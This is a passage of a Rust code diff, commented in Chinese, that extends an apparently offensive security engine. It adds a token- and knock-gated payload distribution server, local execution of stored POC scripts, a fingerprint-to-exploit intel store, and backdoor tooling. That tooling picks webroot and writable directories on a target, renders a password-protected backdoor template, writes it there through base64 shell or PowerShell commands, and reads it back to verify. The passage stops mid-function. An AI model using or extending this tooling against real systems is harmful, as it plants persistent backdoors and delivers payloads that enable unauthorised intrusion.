+    fn http_respond(stream: &mut std::net::TcpStream, code: u16, reason: &str, body: &[u8]) {
+        Self::http_respond_bytes(stream, code, reason, "text/plain; charset=utf-8", body);
+    }
+
+    fn http_respond_bytes(
+        stream: &mut std::net::TcpStream,
+        code: u16,
+        reason: &str,
+        ctype: &str,
+        body: &[u8],
+    ) {
+        use std::io::Write as _;
+        let head = format!(
+            "HTTP/1.1 {code} {reason}\r\nContent-Type: {ctype}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+            body.len()
+        );
+        let _ = stream.write_all(head.as_bytes());
+        let _ = stream.write_all(body);
+        let _ = std::io::Write::flush(stream);
+    }
+
+    /// token 常量时间比较（同长 XOR 折叠不短路；长度差早退会泄露长度——
+    /// token 定长 40 hex，等价无泄露）。
+    fn ct_eq(a: &str, b: &str) -> bool {
+        let (ab, bb) = (a.as_bytes(), b.as_bytes());
+        if ab.len() != bb.len() {
+            return false;
+        }
+        let mut d = 0u8;
+        for (x, y) in ab.iter().zip(bb.iter()) {
+            d |= x ^ y;
+        }
+        d == 0
+    }
+
+    /// token 生成（时间+进程熵源经 SHA-256——非 CSPRNG：操作机场景下 40
+    /// hex 字符的摘要空间不可枚举，够用且诚实；轮换 = 删状态文件重新 serve）。
+    fn gen_token() -> String {
+        static SEQ: AtomicU64 = AtomicU64::new(0);
+        let nanos = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .map(|d| d.as_nanos())
+            .unwrap_or(0);
+        use sha2::Digest as _;
+        let digest = sha2::Sha256::digest(
+            format!(
+                "{}|{}|{}",
+                nanos,
+                std::process::id(),
+                SEQ.fetch_add(1, Ordering::Relaxed)
+            )
+            .as_bytes(),
+        );
+        let hex = format!("{:x}", digest);
+        hex[..crate::model::PAYLOAD_TOKEN_HEX_LEN].to_string()
+    }
+
+    /// 载荷入库（payload_add 臂）：base64 解码 → sha256 内容寻址 blob 落盘
+    /// → 清单条目登记（payload_id 幂等覆盖——同 id 换内容重指向，旧 blob
+    /// 无引用才删盘）。帽 1 MiB（脚本/小件库——不是固件仓库）。
+    pub fn payload_add(
+        &self,
+        payload_id: &str,
+        content_b64: &str,
+        note: Option<&str>,
+    ) -> Result<serde_json::Value, String> {
+        crate::native_plugin::validate_bare_name(payload_id)
+            .map_err(|e| format!("payload_id 非法: {e}"))?;
+        use base64::Engine as _;
+        let content = base64::engine::general_purpose::STANDARD
+            .decode(content_b64.trim())
+            .map_err(|e| format!("content_b64 非法 base64: {e}"))?;
+        if content.is_empty() {
+            return Err("载荷内容为空（解码后 0 字节）——空载荷不入库".to_string());
+        }
+        if content.len() > crate::model::PAYLOAD_MAX_BYTES {
+            return Err(format!(
+                "载荷内容超帽（≤{} 字节，现 {}）",
+                crate::model::PAYLOAD_MAX_BYTES,
+                content.len()
+            ));
+        }
+        use sha2::Digest as _;
+        let sha = format!("{:x}", sha2::Sha256::digest(&content));
+        let p = self.require_data_dir()?;
+        std::fs::create_dir_all(p.payload_blobs_dir())
+            .map_err(|e| format!("blob 目录创建失败: {e}"))?;
+        let mut items = crate::store::PayloadStore::load(&p.payload_manifest_file())?;
+        let prev_sha = items
+            .iter()
+            .find(|e| e.payload_id == payload_id)
+            .map(|e| e.sha256.clone());
+        let orphan = match &prev_sha {
+            Some(old) if *old != sha => {
+                let still_ref = items
+                    .iter()
+                    .any(|e| e.payload_id != payload_id && e.sha256 == *old);
+                if still_ref { None } else { Some(old.clone()) }
+            }
+            _ => None,
+        };
+        let note = note.map(|s| s.trim().to_string()).unwrap_or_default();
+        let new_entry = crate::model::PayloadEntry {
+            payload_id: payload_id.to_string(),
+            sha256: sha.clone(),
+            size: content.len() as u64,
+            note: note.clone(),
+            added_ms: now_ms(),
+        };
+        new_entry.validate()?; // 装配面同闸（清单手编校验同源——size/sha 形态由本臂保证，防未来漂移）
+        match items.iter_mut().find(|e| e.payload_id == payload_id) {
+            Some(e) => {
+                e.sha256 = sha.clone();
+                e.size = content.len() as u64;
+                e.note = note;
+                e.added_ms = now_ms();
+            }
+            None => items.push(new_entry),
+        }
+        std::fs::write(p.payload_blob_file(&sha), &content)
+            .map_err(|e| format!("blob 写入失败: {e}"))?;
+        crate::store::PayloadStore::save(&p.payload_manifest_file(), &items)?;
+        if let Some(old_sha) = orphan {
+            // 引用清零的旧 blob 回收（失败无害——内容寻址残留不碍事）。
+            let _ = std::fs::remove_file(p.payload_blob_file(&old_sha));
+        }
+        Ok(serde_json::json!({
+            "payload_id": payload_id,
+            "sha256": sha,
+            "sha16": &sha[..16],
+            "size": content.len(),
+            "replaced": prev_sha.is_some(),
+            "note": "拉取链 {payload_base}/p/<sha256>?t=<token>（敲门 {payload_base}/k/<knock_token>）",
+        }))
+    }
+
+    /// 载荷清单（payload_list 臂）。
+    pub fn payload_list(&self) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        let items = crate::store::PayloadStore::load(&p.payload_manifest_file())?;
+        let listed: Vec<serde_json::Value> = items.iter().map(|e| e.project()).collect();
+        Ok(serde_json::json!({ "count": listed.len(), "items": listed }))
+    }
+
+    /// 载荷移除（payload_remove 臂）：清单摘条 + 引用计数删 blob（同内容
+    /// 多 id 共享时只摘条不删盘）。
+    pub fn payload_remove(&self, payload_id: &str) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        let mut items = crate::store::PayloadStore::load(&p.payload_manifest_file())?;
+        let Some(pos) = items.iter().position(|e| e.payload_id == payload_id) else {
+            return Err(format!("载荷不存在: {payload_id}"));
+        };
+        let sha = items.remove(pos).sha256;
+        let blob_deleted = if items.iter().any(|e| e.sha256 == sha) {
+            false
+        } else {
+            std::fs::remove_file(p.payload_blob_file(&sha)).is_ok()
+        };
+        crate::store::PayloadStore::save(&p.payload_manifest_file(), &items)?;
+        Ok(serde_json::json!({
+            "removed": true,
+            "payload_id": payload_id,
+            "blob_deleted": blob_deleted,
+        }))
+    }
+
+    /// 分发服务开关（payload_serve 臂）：登记欲态（supervisor 下个周期接管
+    /// 监听——本臂不直接 bind）；token/knock_token 首次启用生成；状态文件
+    /// 持久化 → 重启恢复上次启停态。port 缺省 = 上次或默认口；0 = 系统临时
+    /// 口（实际口以 payload_status 为准）。
+    pub fn payload_serve(
+        &self,
+        enabled: bool,
+        port: Option<u16>,
+    ) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        let mut s = self
+            .payload_state_cached()?
+            .unwrap_or(crate::model::PayloadServerState {
+                schema_version: crate::model::PAYLOAD_SERVER_SCHEMA_VERSION,
+                enabled: false,
+                port: crate::model::PAYLOAD_DEFAULT_PORT,
+                token: String::new(),
+                knock_token: String::new(),
+            });
+        if let Some(port) = port {
+            s.port = port;
+        }
+        if enabled {
+            if s.token.is_empty() {
+                s.token = Self::gen_token();
+            }
+            if s.knock_token.is_empty() {
+                s.knock_token = Self::gen_token();
+            }
+        }
+        s.enabled = enabled;
+        crate::store::PayloadServerStore::save(&p.payload_server_file(), &s)?;
+        *self.payload_state_cache.lock() = None;
+        Ok(serde_json::json!({
+            "enabled": s.enabled,
+            "port": s.port,
+            "token": s.token,
+            "knock_token": s.knock_token,
+            "note": if enabled {
+                "已登记——supervisor 下个轮询周期接管监听（实际口以 payload_status 为准）"
+            } else {
+                "已停登——supervisor 下个轮询周期解除监听（状态保留）"
+            },
+        }))
+    }
+
+    /// 分发服务状态（payload_status 臂）：持久态 + supervisor 投影（实际
+    /// 监听口/绑定错误）+ 开放窗口清单（帽 32 条——审计面）。
+    pub fn payload_status(&self) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        let s = self.payload_state_cached()?;
+        let (serving, actual_port) = {
+            let g = self.payload_listener.lock();
+            let port = g
+                .as_ref()
+                .and_then(|l| l.local_addr().ok())
+                .map(|a| a.port());
+            (g.is_some(), port)
+        };
+        let blobs = crate::store::PayloadStore::load(&p.payload_manifest_file())?.len();
+        let now = now_ms();
+        let windows: Vec<serde_json::Value> = self
+            .knock_windows
+            .lock()
+            .iter()
+            .filter(|(_, exp)| **exp > now)
+            .take(32)
+            .map(|(ip, exp)| {
+                serde_json::json!({ "ip": ip.to_string(), "expires_in_secs": (exp - now) / 1000 })
+            })
+            .collect();
+        let bind_err = self.payload_bind_err.lock().clone();
+        Ok(serde_json::json!({
+            "enabled": s.as_ref().map(|s| s.enabled).unwrap_or(false),
+            "serving": serving,
+            "port": actual_port,
+            "configured_port": s.as_ref().map(|s| s.port),
+            "token": s.as_ref().map(|s| s.token.clone()).unwrap_or_default(),
+            "knock_token": s.as_ref().map(|s| s.knock_token.clone()).unwrap_or_default(),
+            "knock_window_secs": crate::model::PAYLOAD_KNOCK_WINDOW_SECS,
+            "blobs": blobs,
+            "windows": windows,
+            "bind_err": bind_err,
+        }))
+    }
+
+    // -----------------------------------------------------------------------
+    // 本地脚本执行缝（批次 D6——脚本即载荷成员：操作机本地跑通 + pipe
+    // script 步共用执行臂）
+    // -----------------------------------------------------------------------
+
+    /// 本地脚本执行（script_run 臂）：外部 POC/脚本接入缝——脚本先经
+    /// payload_add 入库（内容寻址），本臂临时落盘 + 解释器 spawn 跑通。
+    /// 诚实边界：args 空白切分（无引号语义）；操作机本地执行——宿主安全
+    /// 管线在工具调用层已过闸，风险档 CRITICAL 供 UI 分档展示。
+    pub fn script_run(
+        &self,
+        payload_id: &str,
+        interp: &str,
+        args: Option<&str>,
+        ext: Option<&str>,
+        timeout_secs: Option<u64>,
+    ) -> Result<serde_json::Value, String> {
+        self.script_execute(
+            payload_id,
+            interp,
+            args,
+            ext,
+            timeout_secs,
+            &BTreeMap::new(),
+        )
+    }
+
+    /// 载荷成员本地执行核心（script_run 臂 + pipe script 步共用）：blob 落
+    /// 临时文件 → 解释器 spawn（{payload_path} 占位符 = 临时路径；args 缺
+    /// 占位符时尾追加）→ 超时杀 → 输出双管收集 → 临时文件清理。
+    fn script_execute(
+        &self,
+        payload_id: &str,
+        interp: &str,
+        args_tmpl: Option<&str>,
+        ext: Option<&str>,
+        timeout_secs: Option<u64>,
+        vars: &BTreeMap<String, String>,
+    ) -> Result<serde_json::Value, String> {
+        if self.estop.load(Ordering::SeqCst) {
+            return Err("急停冻结中——脚本执行拒（release 后重试）".to_string());
+        }
+        if interp.trim().is_empty() {
+            return Err("interp 为空——解释器必填（python/sh/cmd…）".to_string());
+        }
+        let ext = match ext {
+            Some(e) => {
+                crate::model::script_ext_valid(e)?;
+                format!(".{e}")
+            }
+            None => ".bin".to_string(),
+        };
+        let p = self.require_data_dir()?;
+        let manifest = crate::store::PayloadStore::load(&p.payload_manifest_file())?;
+        let entry = manifest
+            .iter()
+            .find(|e| e.payload_id == payload_id)
+            .ok_or_else(|| format!("载荷不存在: {payload_id}（payload_list 查看在场清单）"))?;
+        let content = std::fs::read(p.payload_blob_file(&entry.sha256))
+            .map_err(|e| format!("载荷 blob 读取失败: {e}"))?;
+        let tmp_dir = p.payload_tmp_dir();
+        std::fs::create_dir_all(&tmp_dir).map_err(|e| format!("脚本临时目录创建失败: {e}"))?;
+        let tmp_file = tmp_dir.join(format!("{}_{}{ext}", &entry.sha256[..12], now_ms()));
+        std::fs::write(&tmp_file, &content).map_err(|e| format!("脚本临时文件写入失败: {e}"))?;
+        let tmp_disp = tmp_file.display().to_string();
+        let mut v = vars.clone();
+        v.insert("payload_path".to_string(), tmp_disp.clone());
+        let mut argv: Vec<String> = vec![interp.trim().to_string()];
+        match args_tmpl.map(str::trim).filter(|s| !s.is_empty()) {
+            Some(t) => {
+                let rendered = crate::model::render_placeholders(t, &v);
+                let mut appended = false;
+                for a in rendered.split_whitespace() {
+                    argv.push(a.to_string());
+                    if a == tmp_disp {
+                        appended = true;
+                    }
+                }
+                if !appended {
+                    argv.push(tmp_disp.clone());
+                }
+            }
+            None => argv.push(tmp_disp.clone()),
+        }
+        let started = std::time::Instant::now();
+        let budget = std::time::Duration::from_secs(timeout_secs.unwrap_or(30).max(1));
+        let out = Self::spawn_capture(argv, &tmp_disp, budget);
+        let _ = std::fs::remove_file(&tmp_file);
+        let latency = started.elapsed().as_millis() as u64;
+        match out {
+            Ok((code, output, truncated)) => Ok(serde_json::json!({
+                "payload_id": payload_id,
+                "code": code,
+                "output": output,
+                "output_truncated": truncated,
+                "latency_ms": latency,
+            })),
+            Err(e) => Err(format!("{e}（latency_ms={latency}）")),
+        }
+    }
+
+    /// 本地进程 spawn + 双管收集 + 超时杀（CREATE_NO_WINDOW；stdout/stderr
+    /// 各起读线程防管道堵死；超时 kill + 等待回收；输出截帽）。
+    fn spawn_capture(
+        argv: Vec<String>,
+        tag: &str,
+        budget: std::time::Duration,
+    ) -> Result<(Option<i32>, String, bool), String> {
+        use std::io::Read as _;
+        use std::process::{Command, Stdio};
+        let mut cmd = Command::new(&argv[0]);
+        cmd.args(&argv[1..])
+            .stdout(Stdio::piped())
+            .stderr(Stdio::piped())
+            .stdin(Stdio::null());
+        #[cfg(windows)]
+        {
+            use std::os::windows::process::CommandExt as _;
+            cmd.creation_flags(0x0800_0000); // CREATE_NO_WINDOW
+        }
+        let mut child = cmd
+            .spawn()
+            .map_err(|e| format!("解释器 spawn 失败（{tag}）: {e}"))?;
+        let mut stdout = child.stdout.take().ok_or("stdout 管道不可用")?;
+        let mut stderr = child.stderr.take().ok_or("stderr 管道不可用")?;
+        let so = std::thread::spawn(move || {
+            let mut buf = Vec::new();
+            let _ = stdout.read_to_end(&mut buf);
+            buf
+        });
+        let se = std::thread::spawn(move || {
+            let mut buf = Vec::new();
+            let _ = stderr.read_to_end(&mut buf);
+            buf
+        });
+        let deadline = std::time::Instant::now() + budget;
+        let status = loop {
+            match child.try_wait() {
+                Ok(Some(st)) => break Ok(st),
+                Ok(None) if std::time::Instant::now() >= deadline => {
+                    let _ = child.kill();
+                    let _ = child.wait();
+                    break Err(format!("脚本执行超时（>{budget:?}）——已强杀"));
+                }
+                Ok(None) => std::thread::sleep(std::time::Duration::from_millis(20)),
+                Err(e) => {
+                    let _ = child.kill();
+                    let _ = child.wait();
+                    break Err(format!("进程等待失败: {e}"));
+                }
+            }
+        };
+        let mut so_buf = so.join().unwrap_or_default();
+        let se_buf = se.join().unwrap_or_default();
+        so_buf.extend_from_slice(&se_buf);
+        let mut truncated = false;
+        if so_buf.len() > ACTION_STEP_OUTPUT_CAP {
+            truncated = true;
+        }
+        let text: String = String::from_utf8_lossy(&so_buf)
+            .chars()
+            .take(ACTION_STEP_OUTPUT_CAP)
+            .collect();
+        match status {
+            Ok(st) => Ok((st.code(), text, truncated)),
+            Err(e) => Err(e),
+        }
+    }
+
+    // -----------------------------------------------------------------------
+    // 情报库（批次 D7——「指纹→打法」机械主干：intel.json 数据文件语义 +
+    // recon/probe 指纹集交集匹配；AI 选型接入点批次五）
+    // -----------------------------------------------------------------------
+
+    /// 情报库装载（mtime 缓存 + 装载期逐条校验——手编热重载与 intel_add
+    /// 同校验；坏条目诚实拒不缓存坏表，修好即自愈）。
+    fn load_intel_cached(&self) -> Result<Vec<crate::model::IntelEntry>, String> {
+        let cfg = self.require_config_dir()?;
+        let path = crate::store::IntelStore::path(cfg);
+        if !path.is_file() {
+            return Ok(Vec::new());
+        }
+        let mt = std::fs::metadata(&path)
+            .and_then(|m| m.modified())
+            .map_err(|e| format!("情报库 mtime 读取失败: {e}"))?;
+        {
+            let cache = self.intel_cache.lock();
+            if let Some((t, list)) = cache.as_ref()
+                && *t == mt
+            {
+                return Ok(list.clone());
+            }
+        }
+        let list = crate::store::IntelStore::load(cfg)?;
+        for e in &list {
+            e.validate()
+                .map_err(|err| format!("情报库条目非法: {err}（需人工修复）"))?;
+        }
+        *self.intel_cache.lock() = Some((mt, list.clone()));
+        Ok(list)
+    }
+
+    fn save_intel(&self, items: &[crate::model::IntelEntry]) -> Result<(), String> {
+        let cfg = self.require_config_dir()?;
+        crate::store::IntelStore::save(cfg, items)?;
+        *self.intel_cache.lock() = None;
+        Ok(())
+    }
+
+    /// 情报条目入库（intel_add 臂——幂等覆盖同 id；首登 added_ms 保留）。
+    pub fn intel_add(
+        &self,
+        mut entry: crate::model::IntelEntry,
+    ) -> Result<serde_json::Value, String> {
+        entry.validate()?;
+        let mut items = self.load_intel_cached()?;
+        let mut replaced = false;
+        if let Some(old) = items.iter_mut().find(|e| e.intel_id == entry.intel_id) {
+            entry.added_ms = old.added_ms;
+            *old = entry.clone();
+            replaced = true;
+        } else {
+            entry.added_ms = now_ms();
+            items.push(entry.clone());
+        }
+        self.save_intel(&items)?;
+        Ok(serde_json::json!({
+            "added": true,
+            "replaced": replaced,
+            "entry": entry.project(),
+        }))
+    }
+
+    /// 情报条目移除（intel_remove 臂）。
+    pub fn intel_remove(&self, intel_id: &str) -> Result<serde_json::Value, String> {
+        let mut items = self.load_intel_cached()?;
+        let before = items.len();
+        items.retain(|e| e.intel_id != intel_id);
+        if items.len() == before {
+            return Err(format!("情报条目不存在: {intel_id}"));
+        }
+        self.save_intel(&items)?;
+        Ok(serde_json::json!({ "removed": true, "intel_id": intel_id }))
+    }
+
+    /// 情报清单（intel_list 臂）。
+    pub fn intel_list(&self) -> Result<serde_json::Value, String> {
+        let items = self.load_intel_cached()?;
+        let listed: Vec<serde_json::Value> = items.iter().map(|e| e.project()).collect();
+        Ok(serde_json::json!({ "count": listed.len(), "items": listed }))
+    }
+
+    /// 情报检索（intel_search 臂）：子串大小写不敏感扫 title/cve/note/
+    /// poc_ref/fingerprints。
+    pub fn intel_search(&self, query: &str) -> Result<serde_json::Value, String> {
+        let q = query.trim().to_lowercase();
+        if q.is_empty() {
+            return Err("query 为空——检索子串必填".to_string());
+        }
+        let items = self.load_intel_cached()?;
+        let hit: Vec<serde_json::Value> = items
+            .iter()
+            .filter(|e| {
+                e.title.to_lowercase().contains(&q)
+                    || e.cve.to_lowercase().contains(&q)
+                    || e.note.to_lowercase().contains(&q)
+                    || e.poc_ref.to_lowercase().contains(&q)
+                    || e.fingerprints.iter().any(|f| f.to_lowercase().contains(&q))
+            })
+            .map(|e| e.project())
+            .collect();
+        Ok(serde_json::json!({ "count": hit.len(), "query": query, "items": hit }))
+    }
+
+    /// 指纹匹配（intel_match 臂）：输入指纹集 × 条目匹配键双向子串交集
+    ///（大小写不敏感——Web 根指纹粗粒度可用）→ 候选按命中数降序。
+    pub fn intel_match(&self, fingerprints: &[String]) -> Result<serde_json::Value, String> {
+        if fingerprints.is_empty() {
+            return Err("fingerprints 为空——recon/probe 指纹清单必填".to_string());
+        }
+        let inputs: Vec<String> = fingerprints
+            .iter()
+            .map(|f| f.trim().to_lowercase())
+            .filter(|f| !f.is_empty())
+            .collect();
+        if inputs.is_empty() {
+            return Err("fingerprints 全空白——recon/probe 指纹清单必填".to_string());
+        }
+        let items = self.load_intel_cached()?;
+        let mut cands: Vec<(usize, serde_json::Value)> = items
+            .iter()
+            .filter_map(|e| {
+                let mut matched = Vec::new();
+                for f in &e.fingerprints {
+                    let fl = f.to_lowercase();
+                    if inputs.iter().any(|i| i.contains(&fl) || fl.contains(i)) {
+                        matched.push(f.clone());
+                    }
+                }
+                if matched.is_empty() {
+                    None
+                } else {
+                    Some((
+                        matched.len(),
+                        serde_json::json!({
+                            "entry": e.project(),
+                            "hits": matched.len(),
+                            "matched": matched,
+                        }),
+                    ))
+                }
+            })
+            .collect();
+        cands.sort_by_key(|c| std::cmp::Reverse(c.0));
+        let listed: Vec<serde_json::Value> = cands.into_iter().map(|(_, v)| v).collect();
+        Ok(serde_json::json!({ "count": listed.len(), "items": listed }))
     }
 
     /// 缴获入库（capture_add 臂）：base64 内容解码落语料旁车文件 + 元数据；
@@ -2525,6 +5476,7 @@ impl Engine {
             headers,
             body_template,
             trigger_template: trigger_template.unwrap_or("").to_string(),
+            exec: None, // 缴获转入口不带执行通道——操作员经 entry_update 补声明
             probe: EntryProbe::default(),
             probe_fp,
             notes: Vec::new(),
@@ -2592,6 +5544,398 @@ impl Engine {
             }
         }
         s
+    }
+
+    // -----------------------------------------------------------------------
+    // 后门生成与缴获利用（批次 E——语言包模板渲染 + 落点评估 + 部署探活 +
+    // 缴获→利用请求候选〔LLM 臂 / 机械兜底〕）
+    // -----------------------------------------------------------------------
+
+    /// 语言包清单（lang_list 臂）：`<config>/language/<lang>/bd.tmpl` 逐包
+    /// 投影——模板缺席 = has_template false 诚实列不炸清单；目录名排序
+    /// （read_dir 顺序是平台实现细节，清单必须确定性）。
+    pub fn lang_list(&self) -> Result<serde_json::Value, String> {
+        let cfg = self.require_config_dir()?;
+        let root = cfg.join("language");
+        let mut items = Vec::new();
+        let mut notes = Vec::new();
+        if !root.is_dir() {
+            notes.push(
+                "语言包目录缺席（<config>/language/）——bd_deploy 不可用，先部署语言包种子"
+                    .to_string(),
+            );
+            return Ok(serde_json::json!({ "count": 0, "items": items, "notes": notes }));
+        }
+        let mut ents: Vec<_> = match std::fs::read_dir(&root) {
+            Ok(v) => v.filter_map(|e| e.ok()).collect(),
+            Err(e) => return Err(format!("语言包目录读取失败: {e}")),
+        };
+        ents.sort_by_key(|e| e.file_name());
+        for ent in ents {
+            if !ent.path().is_dir() {
+                continue; // 散文件不进清单（语言包 = 子目录形态）
+            }
+            let name = ent.file_name().to_string_lossy().to_string();
+            let (has, chars) = match std::fs::read_to_string(ent.path().join(BD_TEMPLATE_FILE)) {
+                Ok(s) => (true, s.chars().count()),
+                Err(_) => (false, 0),
+            };
+            items.push(serde_json::json!({
+                "lang": name,
+                "has_template": has,
+                "template_chars": chars,
+            }));
+        }
+        Ok(serde_json::json!({ "count": items.len(), "items": items, "notes": notes }))
+    }
+
+    /// 读语言包模板（bd_deploy 内部——lang 缺席/模板缺席同表错误面）。
+    fn load_bd_template(&self, lang: &str) -> Result<String, String> {
+        crate::native_plugin::validate_bare_name(lang).map_err(|e| format!("lang 非法: {e}"))?;
+        let cfg = self.require_config_dir()?;
+        let tmpl = cfg.join("language").join(lang).join(BD_TEMPLATE_FILE);
+        if !tmpl.is_file() {
+            // 可用包清单一并给出（修面指路）。
+            let langs: Vec<String> = match std::fs::read_dir(cfg.join("language")) {
+                Ok(rd) => {
+                    let mut v: Vec<String> = rd
+                        .filter_map(|e| e.ok())
+                        .filter(|e| e.path().is_dir())
+                        .map(|e| e.file_name().to_string_lossy().to_string())
+                        .collect();
+                    v.sort();
+                    v
+                }
+                Err(_) => Vec::new(),
+            };
+            return Err(format!(
+                "语言包 {lang} 模板缺席（{}/{}）——已部署语言包: {}",
+                lang,
+                BD_TEMPLATE_FILE,
+                if langs.is_empty() {
+                    "无".to_string()
+                } else {
+                    langs.join("/")
+                }
+            ));
+        }
+        std::fs::read_to_string(&tmpl).map_err(|e| format!("模板读取失败: {e}"))
+    }
+
+    /// 落点评估（bd_site_eval 臂）：机械规则扫侦察快照 file_lines（目录由
+    /// 文件相对路径前缀推导），webroot/可写面/临时面三类候选排序输出——
+    /// 纯机械零 LLM。候选是「部署参考位」不是「已验证可写」——真实可写性
+    /// 以 bd_deploy 写入+读回探活为准；无侦察快照 = 诚实拒（先 recon_run）。
+    pub fn bd_site_eval(&self, recon_id: Option<&str>) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        let snap = match recon_id.filter(|s| !s.trim().is_empty()) {
+            Some(id) => ReconStore::load(&p.recons_dir(), id)?
+                .ok_or_else(|| format!("侦察快照不存在: {id}"))?,
+            None => {
+                let (snaps, _n) = ReconStore::list(&p.recons_dir());
+                snaps
+                    .last()
+                    .cloned()
+                    .ok_or_else(|| "无侦察快照——先 recon_run 采集结构快照再评估落点".to_string())?
+            }
+        };
+        // 目录全集 = 文件相对路径的**目录前缀**（最后一段是文件名不是目录
+        // ——快照只记文件，目录名从路径前缀逐段推导；单段顶层文件无目录）。
+        let mut dirs: std::collections::BTreeSet<String> = Default::default();
+        for line in &snap.file_lines {
+            let rel = line.split('\t').next().unwrap_or("");
+            let segs: Vec<&str> = rel.split('/').filter(|s| !s.is_empty()).collect();
+            if segs.len() < 2 {
+                continue;
+            }
+            let mut cur = String::new();
+            for seg in &segs[..segs.len() - 1] {
+                if !cur.is_empty() {
+                    cur.push('/');
+                }
+                cur.push_str(seg);
+                dirs.insert(cur.clone());
+            }
+        }
+        let mut cands: Vec<(i64, String, serde_json::Value)> = dirs
+            .iter()
+            .filter_map(|d| {
+                let (classes, matched) = bd_class_dir(d);
+                if classes.is_empty() {
+                    return None;
+                }
+                let base = if classes.contains(&BD_CLASS_WEBROOT) {
+                    60
+                } else if classes.contains(&BD_CLASS_WRITABLE) {
+                    40
+                } else {
+                    30
+                };
+                // 深度惩罚（越浅越靠前——部署参考位浅层优先）。
+                let score = base - (d.matches('/').count() as i64 + 1) * 2;
+                Some((
+                    score,
+                    d.clone(),
+                    serde_json::json!({
+                        "path": d,
+                        "classes": classes,
+                        "score": score,
+                        "why": format!("命中段: {}", matched.join("、")),
+                    }),
+                ))
+            })
+            .collect();
+        cands.sort_by_key(|e| (std::cmp::Reverse(e.0), e.1.clone()));
+        let total = cands.len();
+        let listed: Vec<serde_json::Value> = cands
+            .into_iter()
+            .take(BD_SITE_EVAL_ROWS_CAP)
+            .map(|e| e.2)
+            .collect();
+        Ok(serde_json::json!({
+            "recon_id": snap.recon_id,
+            "root": snap.root,
+            "dirs_seen": dirs.len(),
+            "total": total,
+            "listed": listed.len(),
+            "items": listed,
+            "notes": [
+                "候选 = 机械规则分类参考位（非已验证可写）——真实可写性以 bd_deploy 写入+读回探活为准",
+            ],
+        }))
+    }
+
+    /// 后门部署（bd_deploy 臂）：语言包模板渲染（{pass} 占位直替）→ 经
+    /// 执行通道 base64 写入 → 读回探活（前 16 字节 base64 比对）。急停/赛后
+    /// 闸在 entry_exec 内同源生效；本臂是插件内动作（宿主安全闸在工具调用
+    /// 层已过），探活失败 = 诚实注记不静默（写失败/路径错/权限皆可能——
+    /// 现场复核）。
+    #[allow(clippy::too_many_arguments)]
+    pub fn bd_deploy(
+        &self,
+        entry_id: &str,
+        lang: &str,
+        path: &str,
+        pass: &str,
+        shell: Option<&str>,
+        timeout_secs: Option<u64>,
+    ) -> Result<serde_json::Value, String> {
+        let shell = shell.unwrap_or(BD_SHELL_SH);
+        if !BD_SHELLS.contains(&shell) {
+            return Err(format!(
+                "未知 shell: {shell}（允许 sh|cmd——目标侧命令解释器）"
+            ));
+        }
+        let path = path.trim();
+        if path.is_empty() || path.chars().count() > 256 {
+            return Err("path 必须非空且 ≤256 字符（目标侧落盘路径）".to_string());
+        }
+        if path.contains('\'') || path.contains('\r') || path.contains('\n') {
+            return Err("path 不能含单引号/换行（写入命令单引号包裹——形态不支持）".to_string());
+        }
+        let pl = pass.trim();
+        if pl.chars().count() < 4 || pl.chars().count() > 64 {
+            return Err("pass 必须 4..=64 字符（后门口令——占位直替进模板）".to_string());
+        }
+        if pl.contains('\'') {
+            return Err("pass 不能含单引号（模板引号语境冲突）".to_string());
+        }
+        // 模板渲染：占位符 ⊆ {pass}（未知占位符 loud 拒——模板手编 typo 在
+        // 部署时被看见）；{pass} 直替后字节帽 4KB（b64 后 ≤5462 字符，写入
+        // 命令进 EXEC_CMD_CHARS_CAP 帽内）。
+        let tmpl = self.load_bd_template(lang)?;
+        for ph in crate::model::scan_placeholders(&tmpl) {
+            if ph != "pass" {
+                return Err(format!(
+                    "模板 {lang}/{} 含未知占位符 {{{ph}}}——已知占位符只有 {{pass}}",
+                    BD_TEMPLATE_FILE
+                ));
+            }
+        }
+        let rendered = tmpl.replace("{pass}", pl);
+        if rendered.is_empty() {
+            return Err("模板渲染后为空——语言包模板损坏".to_string());
+        }
+        if rendered.len() > BD_TEMPLATE_RENDER_BYTES_CAP {
+            return Err(format!(
+                "模板渲染后 {} 字节超帽（≤{BD_TEMPLATE_RENDER_BYTES_CAP}）——语言包过大",
+                rendered.len()
+            ));
+        }
+        use base64::Engine as _;
+        let b64 = base64::engine::general_purpose::STANDARD.encode(rendered.as_bytes());
+        // 写入 + 读回探活命令（双壳形态——目标侧解释器决定命令文本）。
+        let (write_cmd, probe_cmd) = if shell == BD_SHELL_CMD {
+            (
+                format!(
+                    "powershell -nop -c \"[IO.File]::WriteAllBytes('{path}',[Convert]::FromBase64String('{b64}'))\""
+                ),
+                format!(
+                    "powershell -nop -c \"[Convert]::ToBase64String([IO.File]::ReadAllBytes('{path}')[0..{}])\"",
+                    BD_PROBE_BYTES - 1
+                ),
+            )
+        } else {
+            (
+                format!("printf %s '{b64}'|base64 -d>'{path}'"),
+                format!("head -c {BD_PROBE_BYTES} '{path}'|base64"),
+            )
+        };
+        for c in [&write_cmd, &probe_cmd] {
+            if c.chars().count() > EXEC_CMD_CHARS_CAP {
+                return Err(format!(
+                    "执行通道命令超帽（≤{EXEC_CMD_CHARS_CAP} 字符，现 {}）——模板过大",
+                    c.chars().count()
+                ));
+            }
+        }
+        let mut notes = Vec::new();
+        let w = self.entry_exec(entry_id, &write_cmd, timeout_secs, None)?;
+        let wcode = w.get("code").and_then(|v| v.as_u64()).unwrap_or(0);
+        // 探活：HTTP 收到响应 ≠ 落盘成功——读回比对才算数。比较前缀取前
+        // 15 字节 = 5 个完整 b64 组（20 字符，组边界对齐）——16 字节里第
+        // 16 字节跨组不齐（全量 b64 的第 21-22 字符混入第 17 字节高位，
+        // 与单独编码 16 字节的补零位不同），直接比 22 字符会确定性假阴性；
+        // sh 侧 GNU base64 单行输出。
+        let expect = &b64[..(BD_PROBE_BYTES / 3 * 4)];
+        let pr = match self.entry_exec(entry_id, &probe_cmd, timeout_secs, None) {
+            Ok(v) => v,
+            Err(e) => {
+                notes.push(format!("读回探活执行失败: {e}"));
+                serde_json::json!({ "code": 0, "output": "" })
+            }
+        };
+        let pout = pr
+            .get("output")
+            .and_then(|v| v.as_str())
+            .unwrap_or("")
